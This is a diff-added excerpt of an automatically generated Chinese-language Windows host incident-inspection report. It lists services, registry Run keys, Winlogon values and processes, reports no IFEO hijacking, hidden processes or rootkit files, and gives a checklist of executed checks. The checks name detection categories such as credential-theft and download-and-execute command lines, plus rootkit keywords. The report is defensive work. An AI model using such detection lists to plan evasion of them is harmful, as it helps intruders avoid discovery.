+  说明: GoogleUpdaterInternalService159.0.8140.0 Auto       State=Stopped  Path="C:\Program Files (x86)\Google\GoogleUpdater\159.0.8140.0\updater.exe" --system --windows-service --service=update-internal
+  说明: GoogleUpdaterService159.0.8140.0 Auto       State=Stopped  Path="C:\Program Files (x86)\Google\GoogleUpdater\159.0.8140.0\updater.exe" --system --windows-service --service=update
+  说明: gupdate                    Auto       State=Stopped  Path="C:\Program Files (x86)\Google\Update\GoogleUpdate.exe" /svc
+  说明: igccservice                Auto       State=Running  Path=C:\Windows\System32\DriverStore\FileRepository\igcc_dch.inf_amd64_1ce07a7b0899010a\OneApp.IGCC.WinService.exe
+  说明: IngressMgr                 Auto       State=Running  Path="C:\Program Files\Sangfor\Ingress3.0.0\IngressMgr.exe"
+  说明: Intel(R) Platform License Manager Service Auto       State=Stopped  Path=C:\Windows\System32\DriverStore\FileRepository\iclsclient.inf_amd64_c25dbc60ad3b371a\lib\PlatformLicenseManagerService.exe
+  说明: IntelAudioService          Auto       State=Running  Path=C:\Windows\System32\DriverStore\FileRepository\intcoed.inf_amd64_3f27c0e4d2852503\AS\IAS\IntelAudioService.exe
+  说明: IntelDisplayUMService      Auto       State=Stopped  Path=C:\Windows\System32\DriverStore\FileRepository\iigd_dch.inf_amd64_bb9ddb7ffdf3c63f\IntelDisplayUMService.exe
+  说明: ipfsvc                     Auto       State=Running  Path=C:\Windows\System32\DriverStore\FileRepository\ipf_cpu.inf_amd64_049e38a37c46edc4\ipf_uf.exe
+  说明: iProtectSvc                Auto       State=Running  Path=C:\Program Files (x86)\Cloud Core\iProtect\iProtectSvc.exe
+  说明: ListaryServiceV2           Auto       State=Running  Path="C:\Program Files\Listary\Listary.Service.exe"
+  说明: LptService                 Auto       State=Running  Path=D:\Environments\Shanhang\Workspace\Device Redirect\LptService.exe
+  说明: MDCoreSvc                  Auto       State=Running  Path="C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.26110.10-0\MpDefenderCoreService.exe"
+  说明: MiDeviceService            Auto       State=Running  Path="C:\Program Files (x86)\Timi Personal Computing\MiService\4.0.0.32\MiDeviceService\MiDeviceService.exe"
+  说明: MiService                  Auto       State=Running  Path="C:\Program Files (x86)\Timi Personal Computing\MiService\4.0.0.32\MiService.exe"
+  说明: nac_monitor                Auto       State=Running  Path="C:\Program Files\Sangfor\NAC\bin\nac_monitor.exe"
+  说明: OfficePLUS Service         Auto       State=Running  Path=C:\Program
+  说明: ...(内容过长已截断，完整内容见 evidence 目录)
+
+[提示] PER-003  注册表 Run/RunOnce 启动项清单（共 10 条）
+  说明: [HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run] SecurityHealth = C:\Windows\system32\SecurityHealthSystray.exe
+  说明: [HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run] RtkAudUService = "C:\Windows\System32\DriverStore\FileRepository\realtekservice.inf_amd64_dc5b44efb3250e04\RtkAudUService64.exe" -background
+  说明: [HKLM:\SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\Run] WPSPhotoPreInstallSetApp = "C:\Program Files (x86)\WPS Office\12.1.0.16704\office6\photolaunch.exe" /photo /setverifyopenflag
+  说明: [HKLM:\SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\Run] vmware-tray.exe = "D:\xiaomiSoftstore\vmware\vmware\vmware-tray.exe"
+  说明: [HKLM:\SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\Run] iSignExecutor = "C:\Program Files (x86)\Cloud Core\iProtect\iSignExecutor.exe" -silence
+  说明: [HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run] OneDrive = "C:\Program Files\Microsoft OneDrive\OneDrive.exe" /background
+  说明: [HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run] BaiduYunDetect = "D:\xiaomiSoftstore\Baiduwangpan\wangpan\BaiduNetdisk\YunDetectService.exe"
+  说明: [HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run] UWST_Agent = "C:\Users\demo\AppData\Local\UWST\UWSTService.exe" service
+  说明: [HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run] QuarkUpdaterTaskUser1.0.0.23 = "C:\Users\demo\AppData\Local\QuarkUpdater\QuarkUpdater\1.0.0.23\updater.exe" --wake --enable-logging --vmodule=*/components/winhttp/*=1,*/components/update_client/*=2,*/chrome/updater/*=2,*/chrome/updater/quark/*=2,*/quark/utils/*=2
+  说明: [HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\Run] MicrosoftEdgeAutoLaunch_7F4B0EEE43EB9256B8E86F89BED6FE8E = "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --no-startup-window --win-session-start
+
+[提示] PER-004  启动文件夹与 Winlogon 配置清单
+  说明: Winlogon\Shell     = explorer.exe
+  说明: Winlogon\Userinit  = C:\Windows\system32\userinit.exe,
+  说明: Winlogon\Taskman   = 
+  说明: Winlogon\Notify    = （无）
+
+[提示] PER-005  未发现 WMI 永久事件订阅
+  说明: root\Subscription 命名空间中 EventFilter / EventConsumer / Binding 均为空。
+
+[提示] PRO-001  进程快照概况（共 407 个进程）
+  说明: PID=31252 vmware-vmx.exe 内存=1783MB 命令=
+  说明: PID=4872 Memory Compression 内存=1305MB 命令=
+  说明: PID=13540 explorer.exe 内存=462MB 命令=C:\Windows\Explorer.EXE
+  说明: PID=12112 MsMpEng.exe 内存=452MB 命令=
+  说明: PID=20964 dwm.exe 内存=445MB 命令=
+  说明: PID=26160 WXWork.exe 内存=430MB 命令="D:\xiaomiSoftstore\qiyeWeChat\WeCom\WXWork\WXWork.exe"
+  说明: PID=15620 DoubaoWork.exe 内存=427MB 命令="D:\xiaomiSoftstore\DoubaoWork\work\DoubaoWork\app\DoubaoWork.exe" --type=renderer --enable-exception-guard-sandbox --no...
+  说明: PID=33204 explorer.exe 内存=418MB 命令=C:\Windows\Explorer.EXE
+
+[提示] RTK-001  未发现 IFEO 映像劫持
+  说明: 已检查 IFEO 子键数：110，未发现 Debugger 或 SilentProcessExit\MonitorProcess 配置。
+
+[提示] RTK-002  进程列表交叉比对未发现隐藏进程
+  说明: 两轮比对：tasklist 与 Get-CimInstance Win32_Process 的 PID 列表一致（排除系统空闲/System 进程，动态短生命周期进程除外）。
+  说明: 两轮 tasklist PID 数分别约 408 / 408。
+
+[提示] RTK-003  drivers 目录未发现 Rootkit 特征命名文件
+  说明: 已检查目录：C:\Windows\System32\drivers，未命中 rootkit/keylog/hook/tdl 等特征命名。
+  说明: driverquery /v 输出已保存至证据文件。
+
+[提示] SYS-001  运行环境与虚拟化/容器识别结果
+  说明: 运行环境：是（虚拟化环境）
+  说明: Manufacturer : XIAOMI
+  说明: Model        : REDMI Book Pro 14 2025
+  说明: HypervisorPresent : True
+  说明: BIOS : XIAOMI / RMAAR4B0P0707
+  说明: --- 虚拟化/容器相关服务 ---
+  说明: （无）
+  说明: --- 虚拟化/容器相关进程 ---
+  说明: （无）
+  说明: --- 容器相关环境变量 ---
+  说明: （无）
+
+
+■ 检查项执行清单
+  [已执行] SYS-01  主机名、操作系统版本与当前用户信息
+  [已执行] SYS-02  磁盘使用率、内存与硬件资源概况
+  [已执行] SYS-03  虚拟化、容器与云主机环境识别
+  [已执行] ACC-01  本地账号清单、隐藏账号与管理员组成员检查
+  [已执行] ACC-02  空口令、口令必需项与本地口令策略检查
+  [已执行] ACC-03  本地账号数据库（SAM/SECURITY）与口令更新时间检查
+  [已执行] ACC-04  特权组成员、UAC 与本地安全选项检查
+  [已执行] ACC-05  凭据缓存与认证安全配置检查（WDigest / 自动登录 / 匿名访问）
+  [已执行] ACC-06  远程桌面（RDP）与 SSH 授权公钥检查
+  [已执行] ACC-07  当前登录会话与账号登录活动检查
+  [已执行] ACC-08  SMB 共享、会话与匿名访问配置检查
+  [已执行] PRO-01  进程快照采集与资源占用 TOP 进程
+  [已执行] PRO-02  可疑进程命令行特征匹配（编码执行 / 下载执行 / 凭据窃取 / 挖矿）
+  [已执行] PRO-03  进程可执行路径异常、系统进程名伪装与数字签名检查
+  [已执行] PRO-04  DLL 注入与自动加载项检查（AppInit_DLLs / AppCertDlls / SafeDllSearchMode）
+  [已执行] PRO-05  内核驱动异常检查（黑名单驱动 / 无签名 / 非标准路径）
+  [已执行] PRO-06  系统引导、恢复环境与内核关键参数检查（bcdedit / BootExecute）
+  [已执行] NET-01  监听端口与所属进程检查
+  [已执行] NET-02  已建立网络连接与公网外联分析
+  [已执行] NET-03  hosts 文件、系统代理、DNS 与路由配置检查
+  [已执行] NET-04  Windows 防火墙状态与端口转发（portproxy）规则检查
+  [已执行] PER-01  计划任务检查（可疑命令、非标准路径、近期注册）
+  [已执行] PER-02  自动启动服务检查（可疑 BinaryPathName、解释器路径、近期变更）
+  [已执行] PER-03  注册表 Run/RunOnce 等启动项检查
+  [已执行] PER-04  启动文件夹与 Winlogon 登录脚本检查
+  [已执行] PER-05  PowerShell 配置文件与登录脚本环境变量检查
+  [已执行] PER-06  WMI 永久事件订阅与其他启动项检查
+  [已执行] FILE-01  关键系统目录与公共目录近期变更文件扫描
+  [已执行] FILE-02  系统关键目录可执行文件数字签名完整性校验
+  [已执行] FILE-03  临时/公共目录可执行文件与可疑脚本样本检查
+  [已执行] FILE-04  隐藏/系统属性文件与异常命名检查
+  [已执行] FILE-05  关键系统目录与敏感文件 ACL 权限过宽检查
+  [跳过：未发现 Web 根目录（如使用自定义路径，可通过 -WebRoot "D:\wwwroot;E:\site" 指定）] FILE-06  Web 目录 Webshell 特征与敏感脚本扫描
+  [已执行] FILE-07  NTFS 备用数据流（ADS）隐藏数据检查
+  [已执行] RTK-01  映像劫持（IFEO Debugger / SilentProcessExit）检查
+  [已执行] RTK-02  隐藏进程检测（tasklist 与 WMI/CIM 进程列表交叉比对）
+  [已执行] RTK-03  常见 Rootkit 驱动文件与内核痕迹检查
+  [跳过：需要管理员权限（请右键以管理员身份运行）] LOG-01  安全日志/系统日志可用性与日志清除事件检查（1102 / 104）
+  [跳过：需要管理员权限（请右键以管理员身份运行）] LOG-02  安全日志登录与账号变更事件分析（4624 / 4625 / 4720 / 4732 等）
+  [已执行] LOG-03  服务安装事件（7045）、计划任务事件与 PowerShell 脚本块日志检查
+  [已执行] LOG-04  PowerShell 命令历史与 Win+R 运行历史检查
+  [已执行] BAS-01  杀毒/EDR 防护状态与 Defender 排除项检查
+  [已执行] BAS-02  SMB 协议与远程管理服务安全基线检查
+  [已执行] BAS-03  账户锁定策略与审核策略配置检查
+  [已执行] BAS-04  系统补丁更新、Windows Update 服务与时间同步检查
+
+----------------------------------------------------------------
+完整可视化报告：report.html
+机器可读结果  ：report.json
+原始证据目录  ：evidence/（各检查项原始命令输出）
+检查项与命令  ：commands.log（执行过的全部命令记录）
+----------------------------------------------------------------
+声明：本报告由工具自动生成，仅基于主机本地只读采集结果，可能存在误报/漏报，请结合人工研判。
+================================================================
